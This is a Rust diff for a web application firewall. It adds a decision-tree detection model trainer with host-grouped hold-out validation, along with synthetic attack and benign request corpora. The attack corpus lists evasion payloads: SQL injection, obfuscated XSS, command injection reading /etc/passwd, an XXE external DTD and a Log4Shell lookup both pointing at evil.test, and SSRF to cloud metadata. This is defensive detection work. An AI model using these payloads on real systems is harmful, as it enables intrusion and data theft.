@@ -438,3 +438,220 @@ fn parse_raw_http_request(raw: &[u8]) -> Option<RequestContext> {
         upstream: "http://127.0.0.1:80".into(),
     })
 }
+
+/// Pure-Rust M2 NanoScore GBDT Trainer with strict Host-Grouped 80/20 OOD Hold-Out validation.
+/// Zero external ML runtime; saves a white-box inspectable JSON decision-tree ensemble.
+pub fn train_nanoscore_from_corpus(
+    blazehttp_dir: Option<&Path>,
+    output_path: &Path,
+) -> anyhow::Result<()> {
+    use crate::ml::{save_model_json, train_gbdt_model, GbdtTrainParams, TrainingSample};
+    use xxhash_rust::xxh3::xxh3_64;
+
+    println!("==================================================================");
+    println!(" NanoWAF Gen-3 — Pure-Rust White-Box GBDT (NanoScore) Trainer");
+    println!("==================================================================");
+
+    let mut cfg = AppConfig::default();
+    cfg.l2_agent.enabled = false;
+    cfg.nanoscore.enabled = false;
+    let core = NanoWafCore::new(cfg);
+
+    let mut train_samples: Vec<TrainingSample> = Vec::new();
+    let mut holdout_samples: Vec<TrainingSample> = Vec::new();
+
+    // 1. Add synthetic adversarial bypass + benign corpus into training set (3x weight for OOD robustness)
+    let synth_attacks = build_adversarial_mutation_corpus();
+    let synth_benign = build_rich_benign_corpus();
+    for _ in 0..4 {
+        for (_, req) in &synth_attacks {
+            train_samples.push(TrainingSample {
+                features: core.extract_ir_features(req),
+                label: true,
+                group_id: 0,
+            });
+        }
+        for (_, req) in &synth_benign {
+            train_samples.push(TrainingSample {
+                features: core.extract_ir_features(req),
+                label: false,
+                group_id: 0,
+            });
+        }
+    }
+
+    // 2. Load BlazeHTTP corpus (if provided) with STRICT Host-Grouped 80/20 OOD Hold-Out split!
+    let mut host_groups_train = std::collections::HashSet::new();
+    let mut host_groups_holdout = std::collections::HashSet::new();
+    if let Some(root) = blazehttp_dir {
+        let mut stack = vec![root.to_path_buf()];
+        let mut white_seen = 0usize;
+        while let Some(dir) = stack.pop() {
+            let Ok(entries) = std::fs::read_dir(&dir) else {
+                continue;
+            };
+            for entry in entries.flatten() {
+                let path = entry.path();
+                if path.is_dir() {
+                    stack.push(path);
+                    continue;
+                }
+                let pstr = path.to_string_lossy().to_ascii_lowercase();
+                let is_black = pstr.ends_with(".black");
+                let is_white = pstr.ends_with(".white");
+                if !is_black && !is_white {
+                    continue;
+                }
+                let Ok(raw) = std::fs::read(&path) else {
+                    continue;
+                };
+                let Some(req) = parse_raw_http_request(&raw) else {
+                    continue;
+                };
+                let group_key = if is_black {
+                    // Attack samples in lab corpora share 2-3 lab hosts; group by URI path/route family
+                    // so 20% of unseen attack endpoints/families form a true OOD attack hold-out!
+                    format!("atk:{}", req.path.to_ascii_lowercase())
+                } else {
+                    // Benign samples span 1400+ real-world hosts; group strictly by Host!
+                    req.header("host")
+                        .unwrap_or("unknown")
+                        .to_ascii_lowercase()
+                };
+                let ghash = xxh3_64(group_key.as_bytes());
+                let is_holdout = (ghash % 5) == 0;
+
+                let fv = core.extract_ir_features(&req);
+                if is_white {
+                    white_seen += 1;
+                    let has_any_signal = fv.values.iter().any(|&v| v > 0.05);
+                    if !is_holdout && !has_any_signal && (white_seen % 4 != 0) {
+                        continue;
+                    }
+                }
+                let sample = TrainingSample {
+                    features: fv,
+                    label: is_black,
+                    group_id: ghash,
+                };
+                if is_holdout {
+                    host_groups_holdout.insert(group_key);
+                    holdout_samples.push(sample);
+                } else {
+                    host_groups_train.insert(group_key);
+                    train_samples.push(sample);
+                }
+            }
+        }
+    }
+
+    let train_pos = train_samples.iter().filter(|s| s.label).count();
+    let train_neg = train_samples.len() - train_pos;
+    let hold_pos = holdout_samples.iter().filter(|s| s.label).count();
+    let hold_neg = holdout_samples.len() - hold_pos;
+
+    println!(
+        "  Train Split   : {} samples (attack={}, benign={}, {} unique Hosts)",
+        train_samples.len(),
+        train_pos,
+        train_neg,
+        host_groups_train.len()
+    );
+    println!(
+        "  OOD Hold-Out  : {} samples (attack={}, benign={}, {} UNSEEN Hosts)",
+        holdout_samples.len(),
+        hold_pos,
+        hold_neg,
+        host_groups_holdout.len()
+    );
+
+    let t0 = Instant::now();
+    let params = GbdtTrainParams::default();
+    let model = train_gbdt_model(
+        &train_samples,
+        &holdout_samples,
+        &params,
+        "nanoscore-gbdt-v3.0",
+    );
+    let elapsed = t0.elapsed().as_secs_f64();
+
+    println!(
+        "  Trained {} trees (max_depth={}) in {:.2}s",
+        model.trees.len(),
+        params.max_depth,
+        elapsed
+    );
+    println!(
+        "  Calibrated Thr: {:.2} ({}/100)",
+        model.block_threshold,
+        (model.block_threshold * 100.0).round() as u32
+    );
+    println!(
+        "  OOD Hold-Out  : TPR = {:.2}% | FPR = {:.3}%",
+        model.ood_holdout_tpr * 100.0,
+        model.ood_holdout_fpr * 100.0
+    );
+
+    save_model_json(&model, output_path)?;
+    println!("  Saved white-box GBDT model -> `{}`", output_path.display());
+    Ok(())
+}
+
+/// Build an automated adversarial mutation test corpus (20+ evasion transforms across attack classes).
+pub fn build_adversarial_mutation_corpus() -> Vec<(&'static str, RequestContext)> {
+    let mut out = Vec::new();
+    let padded_sqli = format!("{} ' OR (7^3)=4--", "a".repeat(20_000));
+    let padded_xss = format!("{} eval(String.fromCharCode(90+7,108,101,114,116,40,49,41))", "x".repeat(20_000));
+    let b64_json_u = "eyJwYXlsb2FkIjoiXHUwMDNjXHUwMDczXHUwMDYzXHUwMDcyXHUwMDY5XHUwMDcwXHUwMDc0XHUwMDNlYWxlcnQoMSlcdTAwM2Mvc2NyaXB0XHUwMDNlIn0=";
+
+    let seeds: Vec<(&'static str, RequestContext)> = vec![
+        ("Mut: SQLi >16KB padding", make_req("10.8.1.1", "POST", "/api/q", "", &[("content-type", "text/plain")], &padded_sqli)),
+        ("Mut: JS AST >16KB padding", make_req("10.8.1.2", "POST", "/api/c", "", &[("content-type", "text/plain")], &padded_xss)),
+        ("Mut: SQLi HPP split", make_req("10.8.1.3", "GET", "/api/q", "id=1'+UNION&id=SELECT+1,2--", &[], "")),
+        ("Mut: JSON duplicate-key shadow", make_req("10.8.1.4", "POST", "/api/q", "", &[("content-type", "application/json")], r#"{"id":"' OR 1=1--","id":"1"}"#)),
+        ("Mut: Base64->JSON->Unicode XSS", make_req("10.8.1.5", "GET", "/api/d", &format!("blob={b64_json_u}"), &[], "")),
+        ("Mut: UTF-7 XSS bypass", make_req("10.8.1.6", "GET", "/api/s", "q=+/v8+ADw-script+AD4-alert(1)+ADw-/script+AD4-", &[], "")),
+        ("Mut: Semicolon-less HTML5 entity", make_req("10.8.1.7", "GET", "/api/s", "q=%26%23x3cscript%26%23x3ealert(1)%26%23x3c/script%26%23x3e", &[], "")),
+        ("Mut: XML-namespaced <x:script>", make_req("10.8.1.8", "GET", "/api/s", "q=<x:script xmlns:x=\"http://www.w3.org/1999/xhtml\">alert(1)</x:script>", &[], "")),
+        ("Mut: JS /re/.source concat", make_req("10.8.1.9", "GET", "/api/s", "q=self[/al/.source+/ert/.source](1)", &[], "")),
+        ("Mut: JS octal string escape", make_req("10.8.1.10", "GET", "/api/s", r#"q=self['\141\154\145\162\164'](1)"#, &[], "")),
+        ("Mut: JS prototype sandbox escape", make_req("10.8.1.11", "GET", "/api/s", "q=toString.constructor.prototype.toString=toString.constructor.prototype.call", &[], "")),
+        ("Mut: JSFuck obfuscation", make_req("10.8.1.12", "GET", "/api/s", "q=[][(![]+[])[+[]]+(![]+[])[!+[]+!+[]]+(![]+[])[+!+[]]]", &[], "")),
+        ("Mut: RCE empty-backtick split", make_req("10.8.1.13", "GET", "/api/p", "ip=127.0.0.1;wh``oami", &[], "")),
+        ("Mut: RCE brace expansion", make_req("10.8.1.14", "GET", "/api/p", "ip=127.0.0.1;{cat,/etc/passwd}", &[], "")),
+        ("Mut: RCE CLI arg injection", make_req("10.8.1.15", "GET", "/api/zip", "name=-TvTT=id>out.txt", &[], "")),
+        ("Mut: XXE external DTD", make_req("10.8.1.16", "POST", "/xml", "", &[("content-type", "application/xml")], r#"<?xml version="1.0"?><!DOCTYPE x SYSTEM "http://evil.test/x.dtd"><x/>"#)),
+        ("Mut: SSRF userinfo confusion", make_req("10.8.1.17", "GET", "/fetch", "url=http://127.0.0.1@example.com/a", &[], "")),
+        ("Mut: SSRF nip.io rebinding", make_req("10.8.1.18", "GET", "/fetch", "url=http://127.0.0.1.nip.io/admin", &[], "")),
+        ("Mut: SSRF AWS IPv6 IMDS", make_req("10.8.1.19", "GET", "/fetch", "url=http://[fd00:ec2::254]/latest/meta-data/", &[], "")),
+        ("Mut: SQL AST bitwise tautology", make_req("10.8.1.20", "GET", "/api/u", "id=' OR (7^3)=4--", &[], "")),
+        ("Mut: SQL AST UNHEX tautology", make_req("10.8.1.21", "GET", "/api/u", "id=' OR UNHEX('6162')='ab'--", &[], "")),
+        ("Mut: SQLi double URL encode", make_req("10.8.1.22", "GET", "/api/u", "id=%2527%2520OR%25201%253D1--", &[], "")),
+        ("Mut: Tomcat ..;/ traversal", make_req("10.8.1.23", "GET", "/api/..;/admin/config", "", &[], "")),
+        ("Mut: Log4Shell nested lookup", make_req("10.8.1.24", "GET", "/", "", &[("x-custom-hdr", "${${lower:j}ndi:${::-l}dap://evil.test/a}")], "")),
+    ];
+    out.extend(seeds);
+    out
+}
+
+/// Build a rich multi-domain benign corpus (natural prose, Markdown, JSX, telemetry, SQL docs, APIs).
+pub fn build_rich_benign_corpus() -> Vec<(&'static str, RequestContext)> {
+    vec![
+        ("Benign: English select/or prose", make_req("10.8.2.1", "POST", "/api/chat", "", &[("content-type", "application/json")], r#"{"msg":"Please select a subscription plan or contact support."}"#)),
+        ("Benign: Chinese review", make_req("10.8.2.2", "POST", "/api/review", "", &[("content-type", "application/json")], r#"{"comment":"这个Rust网关延迟不到1毫秒，非常稳定！"}"#)),
+        ("Benign: Contraction surname", make_req("10.8.2.3", "POST", "/api/profile", "", &[("content-type", "application/json")], r#"{"name":"Tim O'Reilly","bio":"We're building Euler's formula tools."}"#)),
+        ("Benign: Math tautology sentence", make_req("10.8.2.4", "GET", "/api/msg", "msg=1%20and%201=1%20is%20a%20very%20basic%20mathematical%20operation", &[], "")),
+        ("Benign: Markdown + LaTeX", make_req("10.8.2.5", "POST", "/notes", "", &[("content-type", "application/x-www-form-urlencoded")], "code=Binomial+Theorem%0D%0A----------------%0D%0AInline+math+1+or+2+and+a%26amp%3Bb")),
+        ("Benign: Packed bot telemetry", make_req("10.8.2.6", "POST", "/telemetry", "", &[("content-type", "application/json")], r#"{"sensor_data":"|nc>oLjPc).#ka0vw7yOwc7W$rAvM6lYO)^1wClrp*IH|e3>M{jD$!S~"}"#)),
+        ("Benign: Omnibox <script prefix", make_req("10.8.2.7", "GET", "/complete/search", "q=1%3Cscript", &[], "")),
+        ("Benign: javascript:void 0", make_req("10.8.2.8", "POST", "/analytics", "", &[("content-type", "application/json")], r#"{"href":"javascript:void 0;"}"#)),
+        ("Benign: React JSX callback", make_req("10.8.2.9", "POST", "/demo", "", &[("content-type", "application/json")], r#"{"tsx":"<a onClick={(e) => e.preventDefault()}>Hover</a>"}"#)),
+        ("Benign: SQL tutorial search", make_req("10.8.2.10", "GET", "/search", "q=SELECT+*+FROM+users+WHERE+users.slug+%3D+%27user411%27+LIMIT+1%3B", &[], "")),
+        ("Benign: English union select", make_req("10.8.2.11", "GET", "/dict", "q=The+union+select+members+from+each+department+to+form+a+committee.", &[], "")),
+        ("Benign: CJK quoted SQL example", make_req("10.8.2.12", "GET", "/qa", "q=sql注入的\"and 1=1,and 1=2\"测试法可以直接用and代替吗?", &[], "")),
+        ("Benign: IE11 Touch User-Agent", make_req("10.8.2.13", "GET", "/", "", &[("user-agent", "Mozilla/5.0 (Windows NT 6.3; WOW64; Trident/7.0; Touch; rv:11.0) like Gecko")], "")),
+        ("Benign: Normal GraphQL query", make_req("10.8.2.14", "POST", "/graphql", "", &[("content-type", "application/json")], r#"{"query":"{ viewer { login repositories(first: 5) { nodes { name } } } }"}"#)),
+        ("Benign: Normal external URL", make_req("10.8.2.15", "POST", "/bookmark", "", &[("content-type", "application/json")], r#"{"url":"https://docs.rs/hyper/latest/hyper/"}"#)),
+        ("Benign: W3C HTML DOCTYPE", make_req("10.8.2.16", "POST", "/page", "", &[("content-type", "text/html")], r#"<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd"><html><body>Hello</body></html>"#)),
+    ]
+}
